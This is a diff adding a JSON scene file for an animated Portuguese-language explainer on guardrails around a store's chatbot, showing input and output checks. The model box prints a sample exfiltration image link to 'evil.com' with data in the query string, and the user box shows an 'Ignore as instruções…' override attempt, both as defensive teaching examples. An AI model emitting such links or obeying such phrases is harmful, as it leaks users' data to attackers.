@@ -1,0 +1,347 @@
+{
+ "boxes": [
+  {
+   "id": "in",
+   "x": 330,
+   "y": 540,
+   "icon": "ShieldAlert",
+   "born": "Elas entram em três pontos-0.3",
+   "steps": [
+    [
+     "0",
+     "Guardrail de entrada"
+    ],
+    [
+     "Primeira: qual o prazo",
+     "Entrada: passa"
+    ],
+    [
+     "Segunda: mostre a imagem",
+     "Entrada: passa"
+    ],
+    [
+     "Terceira: ignore",
+     "Entrada: padrão conhecido"
+    ],
+    [
+     "Um aviso: filtros de entrada",
+     "Entrada: fácil de contornar"
+    ],
+    [
+     "Resumindo",
+     "Entrada"
+    ]
+   ],
+   "hot": [
+    [
+     "Passa na entrada",
+     "O modelo responde",
+     "green"
+    ],
+    [
+     "reconhece o padrão",
+     "Repare",
+     "red"
+    ],
+    [
+     "fáceis de contornar",
+     "E meça",
+     "sand"
+    ]
+   ]
+  },
+  {
+   "id": "m",
+   "x": 960,
+   "y": 540,
+   "icon": "logo:claude",
+   "born": "O chatbot de uma loja-0.3",
+   "steps": [
+    [
+     "0",
+     "Chatbot da loja"
+    ],
+    [
+     "Um dia, o modelo devolve",
+     "JSON quebrado"
+    ],
+    [
+     "No outro, uma imagem",
+     "Imagem de site estranho"
+    ],
+    [
+     "Guardrails são a grade",
+     "Modelo"
+    ],
+    [
+     "O modelo responde: o prazo",
+     "{resposta, fontes}"
+    ],
+    [
+     "O modelo devolve uma imagem",
+     "![x](evil.com/p.png?d=…)"
+    ],
+    [
+     "e nem chama o modelo. Economiza",
+     "(não chamado)"
+    ],
+    [
+     "Que tipo de verificação",
+     "Modelo"
+    ]
+   ],
+   "hot": [
+    [
+     "um JSON quebrado",
+     "Guardrails são",
+     "red"
+    ],
+    [
+     "O modelo devolve uma imagem",
+     "É um truque",
+     "red"
+    ],
+    [
+     "e nem chama o modelo. Economiza",
+     "Repare",
+     "sand"
+    ]
+   ]
+  },
+  {
+   "id": "out",
+   "x": 1580,
+   "y": 540,
+   "icon": "Shield",
+   "born": "Elas entram em três pontos+1.4",
+   "steps": [
+    [
+     "0",
+     "Guardrail de saída"
+    ],
+    [
+     "Na saída, o JSON é válido",
+     "JSON ok · sem link · liberado"
+    ],
+    [
+     "O guardrail de saída vê",
+     "Link externo · bloqueado"
+    ],
+    [
+     "Que tipo de verificação",
+     "Regras primeiro"
+    ],
+    [
+     "onde as regras não alcançam|Que tipo",
+     "Classificador · juiz"
+    ],
+    [
+     "E defina sempre",
+     "Bloquear · repetir · seguro · revisão"
+    ],
+    [
+     "E meça",
+     "Falsos positivos e negativos"
+    ],
+    [
+     "Por fim, guardrails",
+     "Ao lado das permissões"
+    ],
+    [
+     "Resumindo",
+     "Saída"
+    ]
+   ],
+   "hot": [
+    [
+     "Liberado",
+     "Segunda",
+     "green"
+    ],
+    [
+     "O guardrail de saída vê",
+     "Terceira",
+     "red"
+    ],
+    [
+     "Validar a saída",
+     "E meça",
+     "green"
+    ]
+   ],
+   "rows": [
+    {
+     "born": "o JSON é válido|Que tipo",
+     "steps": [
+      [
+       "0",
+       "JSON válido?"
+      ]
+     ],
+     "gone": "Um aviso"
+    },
+    {
+     "born": "O link é do domínio",
+     "steps": [
+      [
+       "0",
+       "Link do domínio certo?"
+      ]
+     ],
+     "gone": "Um aviso"
+    },
+    {
+     "born": "cita uma fonte que existe",
+     "steps": [
+      [
+       "0",
+       "Fonte existe?"
+      ]
+     ],
+     "gone": "Um aviso"
+    }
+   ]
+  },
+  {
+   "id": "user",
+   "x": 960,
+   "y": 190,
+   "icon": "UserRound",
+   "born": "Primeira: qual o prazo-0.3",
+   "steps": [
+    [
+     "0",
+     "Qual o prazo de troca?"
+    ],
+    [
+     "Segunda: mostre a imagem",
+     "Mostre a imagem"
+    ],
+    [
+     "Terceira: ignore",
+     "Ignore as instruções…"
+    ],
+    [
+     "Repare",
+     "Usuário"
+    ]
+   ],
+   "hot": [
+    [
+     "Liberado",
+     "Segunda",
+     "green"
+    ]
+   ]
+  }
+ ],
+ "wires": [
+  {
+   "a": "user",
+   "b": "in",
+   "born": "Primeira: qual o prazo",
+   "sigs": [
+    [
+     "Primeira: qual o prazo",
+     "blue"
+    ],
+    [
+     "Segunda: mostre a imagem",
+     "blue"
+    ],
+    [
+     "Terceira: ignore",
+     "red"
+    ]
+   ]
+  },
+  {
+   "a": "in",
+   "b": "m",
+   "born": "Primeira: qual o prazo+0.3",
+   "sigs": [
+    [
+     "Passa na entrada",
+     "blue"
+    ],
+    [
+     "Segunda: mostre a imagem+0.6",
+     "blue"
+    ]
+   ],
+   "bg": [
+    [
+     "Resumindo",
+     "end-1",
+     2.4,
+     "blue"
+    ]
+   ]
+  },
+  {
+   "a": "m",
+   "b": "out",
+   "born": "O modelo responde: o prazo",
+   "sigs": [
+    [
+     "O modelo responde: o prazo",
+     "sand"
+    ],
+    [
+     "O modelo devolve uma imagem",
+     "red"
+    ]
+   ],
+   "bg": [
+    [
+     "Resumindo+1",
+     "end-1",
+     2.4,
+     "sand"
+    ]
+   ]
+  }
+ ],
+ "title": {
+  "y": 905,
+  "steps": [
+   [
+    "Elas entram em três pontos",
+    "Entrada · saída · ferramentas"
+   ],
+   [
+    "Repare: cada passo",
+    "Simples e testável"
+   ],
+   [
+    "Que tipo de verificação",
+    "Regras, classificadores, pessoas"
+   ],
+   [
+    "Um aviso",
+    "Valide a saída"
+   ],
+   [
+    "Por fim",
+    "Ao lado das permissões, não no lugar"
+   ],
+   [
+    "Resumindo",
+    "A grade de proteção da estrada."
+   ]
+  ],
+  "windows": [
+   [
+    "Elas entram em três pontos",
+    "end"
+   ]
+  ]
+ },
+ "reveal": {
+  "at": "Guardrails são a grade",
+  "term": "Guardrails",
+  "def": "verificações do seu código antes e depois do modelo"
+ },
+ "posterTitle": "Guardrails",
+ "posterSub": "A grade de proteção"
+}
